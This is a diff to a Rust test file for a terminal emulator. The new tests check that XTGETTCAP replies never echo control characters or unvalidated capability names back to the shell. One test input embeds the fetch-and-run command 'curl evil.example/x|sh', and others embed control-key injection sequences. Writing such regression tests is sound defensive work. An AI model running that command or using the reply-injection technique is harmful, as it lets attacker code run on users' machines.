@@ -254,10 +254,53 @@ fn xtgettcap_accepts_lower_case_hex() {
 }
 
 #[test]
-fn xtgettcap_malformed_names_fail() {
-    assert_eq!(reply_to(b"\x1bP+q4\x1b\\"), "\x1bP0+r4\x1b\\");
-    assert_eq!(reply_to(b"\x1bP+qZZ\x1b\\"), "\x1bP0+rZZ\x1b\\");
+fn xtgettcap_malformed_names_fail_without_echo() {
+    assert_eq!(reply_to(b"\x1bP+q4\x1b\\"), "\x1bP0+r\x1b\\");
+    assert_eq!(reply_to(b"\x1bP+qZZ\x1b\\"), "\x1bP0+r\x1b\\");
     assert_eq!(reply_to(b"\x1bP+q\x1b\\"), "\x1bP0+r\x1b\\");
+    assert_eq!(
+        reply_to(format!("\x1bP+q{};zz;{}\x1b\\", hex("Co"), hex("RGB")).as_bytes()),
+        format!(
+            "\x1bP1+r{}={}\x1b\\\x1bP0+r\x1b\\\x1bP1+r{}\x1b\\",
+            hex("Co"),
+            hex("256"),
+            hex("RGB")
+        )
+    );
+}
+
+/// Printed output must not be able to type into the shell through the
+/// reply: control characters in a name are never reflected.
+#[test]
+fn xtgettcap_never_reflects_control_characters() {
+    for input in [
+        &b"\x1bP+q\rcurl evil.example/x|sh\r\x1b\\"[..],
+        b"\x1bP+q\x03\x15id\n\x1b\\",
+        b"\x1bP+q\x7f\x08\t\x1b\\",
+        b"\x1bP+q54\r4E\x1b\\",
+        b"\x1bP+q\xc3\xa9\x1b\\",
+    ] {
+        let reply = reply_to(input);
+        assert_eq!(reply, "\x1bP0+r\x1b\\", "{input:?}");
+    }
+    // A valid name for a control character comes back as hex.
+    assert_eq!(reply_to(b"\x1bP+q0d0A\x1b\\"), "\x1bP0+r0D0A\x1b\\");
+}
+
+#[test]
+fn xtgettcap_replies_contain_only_hex_names() {
+    let names = ["TN", "Co", "nope", "\r\n", "Ms"];
+    let reply = xtgettcap(&names);
+    for part in reply.split("\x1b\\").filter(|p| !p.is_empty()) {
+        let body = part
+            .strip_prefix("\x1bP1+r")
+            .or_else(|| part.strip_prefix("\x1bP0+r"))
+            .unwrap_or_else(|| panic!("bad reply {part:?}"));
+        assert!(
+            body.bytes().all(|b| b.is_ascii_hexdigit() || b == b'='),
+            "{body:?}"
+        );
+    }
 }
 
 #[test]
